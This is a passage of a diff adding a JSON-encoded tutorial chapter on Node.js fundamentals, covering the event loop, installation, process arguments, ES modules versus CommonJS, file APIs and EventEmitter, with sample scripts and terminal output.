@@ -1,0 +1,2680 @@
+{
+ "id": "node",
+ "title": "Node.js Fundamentals",
+ "sub": "Run JavaScript outside the browser: scripts in zsh pipelines, files, processes and npm packages",
+ "part": "web",
+ "num": "",
+ "time": 100,
+ "level": "intermediate",
+ "goals": [
+  "Install a current Node LTS on the Mac and use the REPL, scripts, arguments, environment variables and exit codes",
+  "Tell ES modules from CommonJS and fix the errors each one produces",
+  "Read and write files, stream a log through a Node script inside a zsh pipeline, and run other programs without shell injection",
+  "Manage packages with npm, and read semver ranges and the lockfile"
+ ],
+ "needs": [
+  "xml",
+  "js-deeper",
+  "scripting"
+ ],
+ "summary": [
+  "Node.js runs JavaScript outside the browser, with files, processes and the network, on one thread and an event loop.",
+  "ES modules and CommonJS are two module systems. The file extension and the nearest `package.json` decide which one loads a `.js` file.",
+  "Read and write files with the promise API, stream a log through a pipeline, and start another program with an argument array, never a shell string built from data.",
+  "npm records the ranges you accept in `package.json` and the exact tree, with integrity hashes, in `package-lock.json`."
+ ],
+ "file": "37-node.gm",
+ "blocks": [
+  {
+   "t": "p",
+   "text": "[XML and Friends](#xml) treated documents as trees you parse, query and build. The JavaScript you wrote in the browser chapters ran inside a page, with a DOM and a sandbox around it. Node.js takes the same language and the same engine, removes the page, and gives you the operating system instead: files, processes, sockets, environment variables, exit codes. In this chapter you will use Node as a scripting tool that sits in zsh pipelines like `awk` does, run other programs safely and manage packages with npm. Building servers is the subject of [the next chapter](#node-servers).",
+   "line": 14
+  },
+  {
+   "t": "callout",
+   "kind": "try",
+   "title": "Make a workspace",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "`mkdir -p ~/lab/node && cd ~/lab/node`, and keep every file from this chapter there. Open the folder in VS Code or PyCharm (since 2026.1 the free PyCharm tier edits JavaScript well; Node.js run configurations and the debugger need the Pro subscription).",
+     "line": 1
+    }
+   ],
+   "line": 16
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "What Node.js is",
+   "id": "what",
+   "line": 19
+  },
+  {
+   "t": "p",
+   "text": "Node is a program, written mostly in C++, that embeds Google's **V8** JavaScript engine (the one in Chrome) and adds two things a browser engine lacks: an **event loop with asynchronous I/O**, provided by the C library **libuv**, and a **standard library** of modules for files, networking, processes and streams. There is no `window`, no `document`, no DOM. There is `process`, `Buffer`, `require` (in CommonJS files) and a module per subsystem, named with the `node:` prefix.",
+   "line": 21
+  },
+  {
+   "t": "code",
+   "lang": "ascii",
+   "attrs": {},
+   "code": "  your code                         server.js, top.js, Express, npm packages\n ────────────────────────────────────────────────────────────────────────────────\n  Node standard library (JS)        ⟪c:node:fs  node:http  node:net  node:stream  node:child_process⟫\n ────────────────────────────────────────────────────────────────────────────────\n  bindings (C++)                    turn a JS call into a C/C++ call and back\n ────────────────────────────────────────────────────────────────────────────────\n  ⟪y:V8⟫                 ⟪g:libuv⟫                         llhttp   OpenSSL   zlib   c-ares\n  parses, compiles,  event loop, timers, sockets,  HTTP     TLS       gzip   DNS\n  runs JS, GC        thread pool (fs, dns.lookup)  parser\n ────────────────────────────────────────────────────────────────────────────────\n  macOS kernel: kqueue, sockets, files, processes",
+   "line": 23
+  },
+  {
+   "t": "p",
+   "text": "The concurrency model is the one you met in [Asynchronous JavaScript](#js-async/event-loop): **one thread runs your JavaScript**, and everything slow (a socket read, a file read, a timer) is started, handed to the operating system or to libuv's small thread pool (4 threads by default), and finished later by a callback that the event loop runs when the call stack is empty. A Node web server handles thousands of idle connections on one thread because waiting costs nothing. The price is the same as in the browser: a CPU-heavy loop blocks every request until it ends.",
+   "line": 37
+  },
+  {
+   "t": "code",
+   "lang": "ascii",
+   "attrs": {},
+   "code": "            ┌──────────────▶ timers        setTimeout / setInterval callbacks that are due\n            │                    │\n            │                 poll          I/O callbacks: data on a socket, a file read finished\n            │                    │          (waits here when there is nothing else to do)\n            │                 check         setImmediate callbacks\n            │                    │\n            └───────────── close           'close' events\n     between every callback: process.nextTick queue, then the promise microtask queue",
+   "line": 39
+  },
+  {
+   "t": "table",
+   "head": [
+    "Topic",
+    "Browser",
+    "Node"
+   ],
+   "rows": [
+    [
+     "Global object",
+     "`window` (also `globalThis`)",
+     "`globalThis`; no `window`"
+    ],
+    [
+     "Page access",
+     "`document`, DOM, CSS",
+     "none"
+    ],
+    [
+     "OS access",
+     "none (sandbox)",
+     "files, processes, sockets, env"
+    ],
+    [
+     "Modules",
+     "`<script type=\"module\">`, URLs",
+     "ES modules or CommonJS, file paths, `node:` built-ins, npm packages"
+    ],
+    [
+     "`fetch`, `URL`, `AbortController`, `structuredClone`",
+     "yes",
+     "yes (fetch is global since Node 18)"
+    ],
+    [
+     "Timers",
+     "return a number",
+     "return a `Timeout` object (with `.unref()`)"
+    ],
+    [
+     "Who can read responses",
+     "CORS rules apply",
+     "no CORS: any URL, any header"
+    ],
+    [
+     "Binary data",
+     "`ArrayBuffer`, `Blob`",
+     "the same, plus `Buffer`"
+    ]
+   ],
+   "title": "",
+   "line": 50
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node -p 'typeof window + \" \" + typeof document + \" \" + typeof process + \" \" + typeof fetch'\nundefined undefined object function\n$ node -p 'os.cpus().length + \" cpus, \" + path.extname(\"access.log\")'\n10 cpus, .log",
+   "line": 62
+  },
+  {
+   "t": "p",
+   "text": "`node -p` evaluates an expression and prints it; `-e` evaluates without printing. In those one-liners, and in the REPL, the core modules (`os`, `path`, `fs`, `http`...) are pre-loaded as globals. In a script file you import them.",
+   "line": 69
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Installing Node on your Mac",
+   "id": "install",
+   "line": 71
+  },
+  {
+   "t": "p",
+   "text": "Up to Node 26, a new major version shipped every six months: **even-numbered** majors became **LTS** (long-term support) in October and got about 30 months of fixes, and odd-numbered ones lived for a few months. From Node 27 the cycle is annual and every major becomes LTS after six months as Current. As of November 2026, according to nodejs.org: Node **26** (\"Lithium\") became the Active LTS line on 28 October 2026, Node **24** (\"Krypton\") and Node **22** (\"Jod\") are in maintenance, and Node 20 is end-of-life. Check nodejs.org for the state on the day you read this, and use an LTS line for anything you want to keep running.",
+   "line": 73
+  },
+  {
+   "t": "table",
+   "head": [
+    "Way to install",
+    "Command",
+    "Good for"
+   ],
+   "rows": [
+    [
+     "Homebrew, newest release",
+     "`brew install node`",
+     "one Node for everything; Homebrew's `node` formula tracks the newest release line (26 at the time of writing)"
+    ],
+    [
+     "Homebrew, a fixed LTS line",
+     "`brew install node@24`",
+     "pinning an older line; it is keg-only, so you add its `bin` folder to `PATH` yourself"
+    ],
+    [
+     "fnm (version manager)",
+     "`brew install fnm`",
+     "switching versions per project (`.node-version` or `.nvmrc` files)"
+    ],
+    [
+     "nvm (version manager)",
+     "install script from the nvm README",
+     "the same idea, the most widely documented; slower shell start"
+    ]
+   ],
+   "title": "",
+   "line": 75
+  },
+  {
+   "t": "p",
+   "text": "With fnm, the three steps are: install it, let it hook into zsh, install the LTS line (26, the Active LTS since October 2026) and make it the default.",
+   "line": 83
+  },
+  {
+   "t": "code",
+   "lang": "sh",
+   "attrs": {},
+   "code": "brew install fnm\necho 'eval \"$(fnm env --use-on-cd --shell zsh)\"' >> ~/.zshrc\nsource ~/.zshrc\nfnm install 26\nfnm default 26",
+   "line": 85
+  },
+  {
+   "t": "p",
+   "text": "With `--use-on-cd`, entering a folder that contains a `.node-version` or `.nvmrc` file switches Node automatically. Whatever you chose, check what you got:",
+   "line": 93
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node -v\nv22.22.0\n$ npm -v\n10.9.4\n$ which -a node\n/opt/homebrew/bin/node",
+   "line": 95
+  },
+  {
+   "t": "p",
+   "text": "This sample came from a Node 22 machine; with the current LTS you will see v26.x and npm 11 or later. `npm` (the package manager) and `npx` (run a package's command) come with Node.",
+   "line": 104
+  },
+  {
+   "t": "callout",
+   "kind": "mac",
+   "title": "One Node at a time",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "Homebrew's `node`, fnm and nvm can coexist, and then the first `node` on `PATH` wins, with surprises such as global packages that vanish. `which -a node` lists every `node` zsh sees. Pick one method; if you switch, `brew uninstall node` first.",
+     "line": 1
+    }
+   ],
+   "line": 106
+  },
+  {
+   "t": "cmd",
+   "name": "node",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Run JavaScript files, one-liners or an interactive REPL outside the browser.",
+   "syntax": "node [options] [script.js [args...]]      node -e CODE      node -p EXPR",
+   "how": [
+    {
+     "t": "p",
+     "text": "With a file name, Node loads it as the entry module (ES module or CommonJS, see [Modules](#node/modules)), runs its top level, then keeps running while the event loop has work: open servers, pending timers, unfinished reads. When nothing is left, the process exits with `process.exitCode` (0 unless you set it). Everything after the script name lands in `process.argv`, untouched.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "runtime",
+    "cli"
+   ],
+   "see": [
+    "npm run",
+    "node --test",
+    "node --inspect"
+   ],
+   "flags": [
+    {
+     "f": "-e CODE",
+     "d": "evaluate CODE (core modules are available as globals)"
+    },
+    {
+     "f": "-p EXPR",
+     "d": "evaluate and print the result"
+    },
+    {
+     "f": "--watch",
+     "d": "restart when the script or a file it imports changes (stable since Node 22)"
+    },
+    {
+     "f": "--test",
+     "d": "run test files with the built-in runner"
+    },
+    {
+     "f": "--inspect",
+     "d": "open the debugger on 127.0.0.1:9229 (`--inspect-brk` also pauses on line 1)"
+    },
+    {
+     "f": "--env-file=.env",
+     "d": "load environment variables from a file before the script starts"
+    },
+    {
+     "f": "--run NAME",
+     "d": "run a package.json script without npm (Node 22+)"
+    }
+   ],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Run a script with arguments",
+     "code": "node top.js 5 < ~/lab/access.log",
+     "out": "",
+     "anat": null,
+     "line": 124
+    },
+    {
+     "kind": "pipe",
+     "desc": "Use Node as a JSON filter in a shell pipeline when jq is not installed",
+     "code": "curl -s http://localhost:3000/api/status | node -e 'let s = \"\"; process.stdin.on(\"data\", (c) => (s += c)).on(\"end\", () => console.log(JSON.parse(s).uptime))'",
+     "out": "",
+     "anat": [
+      {
+       "tok": "curl -s http://localhost:3000/api/status",
+       "exp": "print the JSON body of a local API"
+      },
+      {
+       "tok": "|",
+       "exp": "feed it to Node's stdin"
+      },
+      {
+       "tok": "node -e",
+       "exp": "evaluate the quoted program"
+      },
+      {
+       "tok": "process.stdin.on(\"data\", ...)",
+       "exp": "collect each chunk as it arrives"
+      },
+      {
+       "tok": ".on(\"end\", ...)",
+       "exp": "when stdin closes, parse the whole text and print one field"
+      }
+     ],
+     "line": 126
+    }
+   ],
+   "gotchas": [
+    "`node script.js` runs from the folder you are in. Relative file paths inside the script resolve against that folder (`process.cwd()`), not against the script's own location."
+   ],
+   "notes": [],
+   "line": 109
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "The REPL, scripts and the process object",
+   "id": "process",
+   "line": 138
+  },
+  {
+   "t": "p",
+   "text": "Type `node` and you are in the **REPL** (read, evaluate, print, loop). It prints the value of every expression, keeps `_` as the last result and `_error` as the last exception, supports top-level `await`, and completes names with Tab.",
+   "line": 140
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node\nWelcome to Node.js v22.22.0.\nType \".help\" for more information.\n> 0.1 + 0.2\n0.30000000000000004\n> _ * 10\n3.0000000000000004\n> const ports = [22, 80, 443]\nundefined\n> ports.map((p) => p + 1)\n[ 23, 81, 444 ]\n> JSON.parse('{bad')\nUncaught:\nSyntaxError: Expected property name or '}' in JSON at position 1 (line 1 column 2)\n> _error.message\n\"Expected property name or '}' in JSON at position 1 (line 1 column 2)\"\n> .exit",
+   "line": 142
+  },
+  {
+   "t": "p",
+   "text": "Dot-commands: `.editor` (multi-line mode; finish with [[Ctrl+D]]), `.load file.js`, `.save file.js`, `.break` to escape a half-typed block, `.exit` or [[Ctrl+D]] to leave.",
+   "line": 162
+  },
+  {
+   "t": "p",
+   "text": "A script is a file. This one prints facts from the global `process` object, which describes the running process:",
+   "line": 164
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "hello.js"
+   },
+   "code": "#!/usr/bin/env node\n// hello.js: the smallest useful Node program\nconsole.log(`Node ${process.version} on ${process.platform}/${process.arch}`);\nconsole.log(`pid ${process.pid}, cwd ${process.cwd()}`);",
+   "line": 166
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node hello.js\nNode v22.22.0 on darwin/arm64\npid 4127, cwd /Users/you/lab/node\n$ chmod +x hello.js && ./hello.js\nNode v22.22.0 on darwin/arm64\npid 4131, cwd /Users/you/lab/node",
+   "line": 173
+  },
+  {
+   "t": "p",
+   "text": "The shebang line `#!/usr/bin/env node` lets the kernel run the file directly once it is executable, exactly as with zsh and Python scripts in [Scripting](#scripting). Node ignores that first line.",
+   "line": 182
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Arguments, environment and exit codes",
+   "id": "arguments-environment-and-exit-codes",
+   "line": 184
+  },
+  {
+   "t": "p",
+   "text": "A command-line tool needs four things from its process: arguments, environment variables, a way to report errors, and an exit status. `process.argv` is an array: the path of the `node` binary, the path of the script, then your arguments as strings. `util.parseArgs` turns them into options without a dependency.",
+   "line": 186
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "args.js"
+   },
+   "code": "// args.js: arguments, options, environment and exit codes\nimport { parseArgs } from 'node:util';\n\nconsole.log('raw:', process.argv.slice(2));\n\nconst { values, positionals } = parseArgs({\n  options: {\n    timeout: { type: 'string', short: 't', default: '1000' },\n    verbose: { type: 'boolean', short: 'v', default: false },\n  },\n  allowPositionals: true,\n});\nconsole.log('parsed:', values, positionals);\n\nif (positionals.length === 0) {\n  console.error('usage: node args.js HOST... [-t ms] [-v]');\n  process.exitCode = 2; // exit status for \"used wrongly\"\n} else {\n  const timeout = Number(values.timeout);\n  const user = process.env.USER ?? 'unknown';\n  console.log(`${user} will probe ${positionals.join(', ')} with a ${timeout} ms timeout`);\n}",
+   "line": 188
+  },
+  {
+   "t": "p",
+   "text": "The `import` line works because `~/lab/node` will be an ES-module package. Make it one now (the next section explains why):",
+   "line": 213
+  },
+  {
+   "t": "code",
+   "lang": "sh",
+   "attrs": {},
+   "code": "cd ~/lab/node && npm init -y && npm pkg set type=module",
+   "line": 215
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node args.js 192.168.1.1 192.168.1.50 -t 500 -v; echo \"status $?\"\nraw: [ '192.168.1.1', '192.168.1.50', '-t', '500', '-v' ]\nparsed: [Object: null prototype] { timeout: '500', verbose: true } [ '192.168.1.1', '192.168.1.50' ]\nyou will probe 192.168.1.1, 192.168.1.50 with a 500 ms timeout\nstatus 0\n$ node args.js; echo \"status $?\"\nraw: []\nparsed: [Object: null prototype] { timeout: '1000', verbose: false } []\nusage: node args.js HOST... [-t ms] [-v]\nstatus 2\n$ node args.js --port 80 2>&1 | grep '^TypeError'\nTypeError [ERR_PARSE_ARGS_UNKNOWN_OPTION]: Unknown option '--port'. To specify a positional argument starting with a '-', place it at the end of the command after '--', as in '-- \"--port\"\n$ PORT=8080 node -p 'process.env.PORT'\n8080",
+   "line": 219
+  },
+  {
+   "t": "p",
+   "text": "Option values arrive as strings (`'500'`), so convert them. The usage message went to **stderr** with status 2, so `node args.js || echo failed` works in zsh. An unknown option throws, and an uncaught exception prints the stack and exits with status 1. `PORT=8080 node ...` sets a variable for one command, as for any program.",
+   "line": 236
+  },
+  {
+   "t": "callout",
+   "kind": "gotcha",
+   "title": "process.exit() can lose output",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "`process.exit(2)` stops the process immediately, even if output written with `process.stdout.write` to a pipe has not been flushed yet. Setting `process.exitCode = 2` and letting the program end naturally always delivers everything. Use `process.exit()` only when you must stop at once.",
+     "line": 1
+    }
+   ],
+   "line": 238
+  },
+  {
+   "t": "p",
+   "text": "`process.argv` is the argument array. `util.parseArgs()` turns those strings into options. `process.env` holds the environment as strings. `process.exitCode` is the status the process reports when it ends naturally. `process.stdout.write()` writes bytes without the newline `console.log` adds. The cards stand in the [Command reference](#node/ref-process)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Modules: ES modules and CommonJS",
+   "id": "modules",
+   "line": 323
+  },
+  {
+   "t": "p",
+   "text": "Node has two module systems, and you will meet both. **CommonJS** (CJS) is Node's original: `require()` loads a file synchronously and returns its `module.exports`. **ES modules** (ESM) are the standard from [JavaScript in depth](#js-deeper): `import` and `export`, loaded asynchronously, with top-level `await`, the same syntax the browser runs. New code should be ESM. Old tutorials, many config files and some packages are still CJS.",
+   "line": 325
+  },
+  {
+   "t": "table",
+   "head": [
+    "Decides the format",
+    "ES module",
+    "CommonJS"
+   ],
+   "rows": [
+    [
+     "file extension",
+     "`.mjs`",
+     "`.cjs`"
+    ],
+    [
+     "`.js` file, nearest `package.json` has",
+     "`\"type\": \"module\"`",
+     "`\"type\": \"commonjs\"` or no `type`"
+    ],
+    [
+     "load a module",
+     "`import x from './x.js'` (extension required)",
+     "`const x = require('./x')`"
+    ],
+    [
+     "export",
+     "`export function f()`, `export default`",
+     "`module.exports = { f }`"
+    ],
+    [
+     "this file's path",
+     "`import.meta.filename`, `import.meta.dirname`",
+     "`__filename`, `__dirname`"
+    ],
+    [
+     "top-level `await`",
+     "yes",
+     "no"
+    ]
+   ],
+   "title": "",
+   "line": 327
+  },
+  {
+   "t": "p",
+   "text": "Node looks up the **nearest** `package.json` above the file. That is why you ran `npm pkg set type=module`: every `.js` file in `~/lab/node` is now an ES module, and a file that must stay CommonJS gets the `.cjs` extension.",
+   "line": 337
+  },
+  {
+   "t": "code",
+   "lang": "ascii",
+   "attrs": {},
+   "code": "  modules.js (ESM entry)\n   ├── import isPrivate, { serviceName } from ⟪c:'./lib/netutil.js'⟫   ESM: named + default export\n   ├── import legacy from ⟪y:'./legacy.cjs'⟫                         CJS: module.exports becomes the default\n   └── import { readFile } from ⟪g:'node:fs/promises'⟫                 built-in, never on disk, never shadowed",
+   "line": 339
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "lib/netutil.js"
+   },
+   "code": "// lib/netutil.js: an ES module (package.json says \"type\": \"module\")\nconst SERVICES = { 22: 'ssh', 53: 'dns', 80: 'http', 443: 'https', 445: 'smb' };\n\nexport function serviceName(port) {\n  return SERVICES[port] ?? 'unknown';\n}\n\nexport default function isPrivate(ip) {\n  const [a, b] = ip.split('.').map(Number);\n  return a === 10 || (a === 172 && b >= 16 && b <= 31) || (a === 192 && b === 168);\n}",
+   "line": 346
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "legacy.cjs"
+   },
+   "code": "// legacy.cjs: the .cjs extension forces CommonJS, whatever package.json says\nconst path = require('node:path');\n\nfunction describe(file) {\n  return `${path.basename(file)} lives in ${path.basename(__dirname)}/`;\n}\n\nmodule.exports = { describe };",
+   "line": 360
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "modules.js"
+   },
+   "code": "// modules.js: import an ES module, a CommonJS module and a built-in\nimport isPrivate, { serviceName } from './lib/netutil.js';\nimport legacy from './legacy.cjs';\nimport { readFile } from 'node:fs/promises';\n\nconsole.log(serviceName(22), serviceName(8443));\nconsole.log(isPrivate('192.168.1.50'), isPrivate('93.184.216.34'));\nconsole.log(legacy.describe('/Users/you/lab/access.log'));\nconsole.log(import.meta.filename);\nconsole.log(import.meta.dirname);\n\n// read a file next to this module, wherever you run it from\nconst pkg = JSON.parse(await readFile(new URL('./package.json', import.meta.url), 'utf8'));\nconsole.log(`package type: ${pkg.type}`);",
+   "line": 371
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ mkdir -p lib    # then create the three files above\n$ node modules.js\nssh unknown\ntrue false\naccess.log lives in node/\n/Users/you/lab/node/modules.js\n/Users/you/lab/node\npackage type: module",
+   "line": 388
+  },
+  {
+   "t": "p",
+   "text": "Now break it on purpose. Put CommonJS syntax into an ES module and read what Node says:",
+   "line": 399
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ echo \"const fs = require('node:fs');\" > oops.js && node oops.js\nfile:///Users/you/lab/node/oops.js:1\nconst fs = require('node:fs');\n           ^\n\nReferenceError: require is not defined in ES module scope, you can use import instead\nThis file is being treated as an ES module because it has a '.js' file extension and '/Users/you/lab/node/package.json' contains \"type\": \"module\". To treat it as a CommonJS script, rename it to use the '.cjs' file extension.\n$ echo \"console.log(__dirname);\" > oops.js && node oops.js 2>&1 | grep Error\nReferenceError: __dirname is not defined in ES module scope\n$ rm oops.js",
+   "line": 401
+  },
+  {
+   "t": "p",
+   "text": "The message names both fixes: use `import`, or rename to `.cjs`. In ESM, `__dirname` becomes `import.meta.dirname` (Node 20.11+), and `new URL('./file', import.meta.url)` builds a path relative to the module itself.",
+   "line": 414
+  },
+  {
+   "t": "callout",
+   "kind": "gotcha",
+   "title": "The MODULE_TYPELESS_PACKAGE_JSON warning",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "Node 22.7 and later detect ESM syntax in a `.js` file even without `\"type\": \"module\"`, re-parse it as ESM and run it. If a `package.json` without a `type` field is nearby, they also print `Warning: Module type of file:///... is not specified and it doesn't parse as CommonJS. Reparsing as ES module because module syntax was detected.` The warning is the fix request: add `\"type\": \"module\"`. Relying on detection costs a second parse and confuses tools.",
+     "line": 1
+    }
+   ],
+   "line": 416
+  },
+  {
+   "t": "p",
+   "text": "Since Node 22.12, a CommonJS file can also `require()` an ES module that has no top-level `await`, which ends most interop pain. The other direction always worked: `import` loads CommonJS, and `module.exports` becomes the default export.",
+   "line": 419
+  },
+  {
+   "t": "p",
+   "text": "`import` loads an ES module, a CommonJS module, a built-in or a package. `require()` loads a CommonJS module synchronously. `import.meta.dirname` is the folder of the current ES module. The cards stand in the [Command reference](#node/ref-modules)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Files, paths and the operating system",
+   "id": "fs",
+   "line": 476
+  },
+  {
+   "t": "p",
+   "text": "The `node:fs` module comes in three flavours: callbacks (`fs.readFile(path, cb)`), synchronous (`fs.readFileSync`) and promises (`node:fs/promises`). Use the promise API with `await` in new code. Use the `Sync` versions only in short scripts or at startup, because they block the event loop, and in a server that blocks every client. Paths are built with `node:path`, never with string concatenation.",
+   "line": 478
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "inventory.js"
+   },
+   "code": "// inventory.js: list the files in a folder by size and save the result as JSON\nimport { readdir, stat, mkdir, writeFile } from 'node:fs/promises';\nimport path from 'node:path';\nimport os from 'node:os';\n\nconst dir = path.resolve(process.argv[2] ?? path.join(os.homedir(), 'lab', 'data'));\nconst entries = await readdir(dir, { withFileTypes: true });\n\nconst rows = [];\nfor (const entry of entries) {\n  if (!entry.isFile()) continue; // skips archive/ and other folders\n  const full = path.join(dir, entry.name);\n  const info = await stat(full);\n  rows.push({ name: entry.name, ext: path.extname(entry.name), bytes: info.size });\n}\nrows.sort((a, b) => b.bytes - a.bytes);\nconsole.table(rows);\n\nawait mkdir('out', { recursive: true }); // no error if it already exists\nconst target = path.join('out', 'inventory.json');\nawait writeFile(target, JSON.stringify(rows, null, 2) + '\\n');\nconsole.log(`wrote ${rows.length} rows to ${target}`);",
+   "line": 480
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node inventory.js\n┌─────────┬──────────────────────┬────────┬───────┐\n│ (index) │ name                 │ ext    │ bytes │\n├─────────┼──────────────────────┼────────┼───────┤\n│ 0       │ 'gamma.log'          │ '.log' │ 155   │\n│ 1       │ 'delta.log'          │ '.log' │ 149   │\n│ 2       │ 'report-2026-09.csv' │ '.csv' │ 68    │\n│ 3       │ 'alpha.txt'          │ '.txt' │ 32    │\n│ 4       │ 'beta.txt'           │ '.txt' │ 18    │\n└─────────┴──────────────────────┴────────┴───────┘\nwrote 5 rows to out/inventory.json\n$ node inventory.js ~/lab/nope 2>&1 | grep Error\nError: ENOENT: no such file or directory, scandir '/Users/you/lab/nope'",
+   "line": 505
+  },
+  {
+   "t": "p",
+   "text": "Errors from `fs` carry a `code` that you branch on: `ENOENT` (no such file), `EACCES` (permission denied), `EEXIST` (already exists), `EISDIR`, `ENOTDIR`. Check `err.code`, never the message text, which can change between versions.",
+   "line": 521
+  },
+  {
+   "t": "table",
+   "head": [
+    "Function (`node:fs/promises`)",
+    "Does",
+    "Shell equivalent"
+   ],
+   "rows": [
+    [
+     "`readFile(p, 'utf8')`",
+     "whole file as a string",
+     "`cat`"
+    ],
+    [
+     "`writeFile(p, data)`",
+     "create or replace",
+     "`>`"
+    ],
+    [
+     "`appendFile(p, data)`",
+     "add to the end",
+     "`>>`"
+    ],
+    [
+     "`readdir(p, { withFileTypes: true })`",
+     "entries with `isFile()`/`isDirectory()`",
+     "`ls`"
+    ],
+    [
+     "`stat(p)`",
+     "size, times, mode",
+     "`stat -f`"
+    ],
+    [
+     "`mkdir(p, { recursive: true })`",
+     "create with parents",
+     "`mkdir -p`"
+    ],
+    [
+     "`rename(a, b)`",
+     "move, atomic on one volume",
+     "`mv`"
+    ],
+    [
+     "`rm(p, { recursive: true, force: true })`",
+     "delete a tree",
+     "`rm -rf` (same danger)"
+    ],
+    [
+     "`cp(a, b, { recursive: true })`",
+     "copy a tree",
+     "`cp -R`"
+    ]
+   ],
+   "title": "",
+   "line": 523
+  },
+  {
+   "t": "p",
+   "text": "`fs.readFile()` reads a whole file. `fs.writeFile()` creates or replaces one: the parent folder must exist (`mkdir` first), and data you cannot lose is written to a temporary file and then `rename`d over the original, so readers never see half of one. `fs.readdir()` lists a folder. `fs.stat()` reports size, times and type. `path.join()` joins path segments. `node:os` reports facts about the machine. The cards stand in the [Command reference](#node/ref-fs)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Events, streams and Node in a zsh pipeline",
+   "id": "streams",
+   "line": 645
+  },
+  {
+   "t": "p",
+   "text": "Two ideas run through the whole standard library. An **EventEmitter** is an object you can subscribe to by event name: servers emit `'request'`, sockets emit `'data'` and `'close'`, processes emit `'exit'`. A **stream** is an EventEmitter that moves data in chunks: Readable (files you read, `process.stdin`, an incoming HTTP request), Writable (`process.stdout`, a file you write, an HTTP response), and Transform (gzip, line splitting) in between.",
+   "line": 647
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "emitter.js"
+   },
+   "code": "// emitter.js: EventEmitter calls listeners synchronously, in registration order\nimport { EventEmitter } from 'node:events';\n\nclass Monitor extends EventEmitter {\n  report(host, up) {\n    this.emit('result', host, up);\n    if (!up) this.emit('down', host);\n  }\n}\n\nconst monitor = new Monitor();\nmonitor.on('result', (host, up) => console.log(`result ${host} ${up ? 'up' : 'DOWN'}`));\nmonitor.once('down', (host) => console.log(`ALERT first outage: ${host}`));\n\nconsole.log('before');\nmonitor.report('192.168.1.1', true);\nmonitor.report('192.168.1.60', false);\nmonitor.report('192.168.1.70', false);\nconsole.log('after; down listeners left:', monitor.listenerCount('down'));\n\nmonitor.emit('error', new Error('probe socket failed')); // nobody listens for 'error'\nconsole.log('never printed');",
+   "line": 649
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node emitter.js; echo \"status $?\"\nbefore\nresult 192.168.1.1 up\nresult 192.168.1.60 DOWN\nALERT first outage: 192.168.1.60\nresult 192.168.1.70 DOWN\nafter; down listeners left: 0\nfile:///Users/you/lab/node/emitter.js:21\nmonitor.emit('error', new Error('probe socket failed')); // nobody listens for 'error'\n                      ^\n\nError: probe socket failed\n    at file:///Users/you/lab/node/emitter.js:21:23\nEmitted 'error' event on Monitor instance at:\n    at file:///Users/you/lab/node/emitter.js:21:9\nstatus 1",
+   "line": 674
+  },
+  {
+   "t": "p",
+   "text": "Three facts are visible. `emit` is **synchronous**: every listener ran before `report` returned, between `before` and `after`. `once` removed itself after one call. And `'error'` is special: emitting it with no listener **throws**, which crashes the process. Every socket, stream and server you create can emit `'error'`, so attach a listener or the first network hiccup kills your program.",
+   "line": 693
+  },
+  {
+   "t": "cmd",
+   "name": "EventEmitter",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Base class for objects that emit named events to registered listener functions.",
+   "syntax": "emitter.on(name, fn)  emitter.once(name, fn)  emitter.off(name, fn)  emitter.emit(name, ...args)  await once(emitter, name)",
+   "how": [
+    {
+     "t": "p",
+     "text": "An emitter keeps a map from event name to an array of listeners. `emit` calls them synchronously, in order, with the arguments you pass, and returns whether there were any. Extend `EventEmitter` to give your own classes events, as the monitor in the [Capstone: a LAN Dashboard](#web-capstone) will. More than 10 listeners for one event prints a possible-leak warning, because adding a listener per request and never removing it is a classic memory leak.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "events",
+    "async"
+   ],
+   "see": [
+    "fs.createReadStream()",
+    "http.createServer()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Wait for a server to be ready",
+     "code": "import { once } from 'node:events';\nimport http from 'node:http';\nconst server = http.createServer().listen(0);\nawait once(server, 'listening');\nconsole.log('port', server.address().port);\nserver.close();",
+     "out": "",
+     "anat": null,
+     "line": 703
+    },
+    {
+     "kind": "pipe",
+     "desc": "Turn events into lines another program can read",
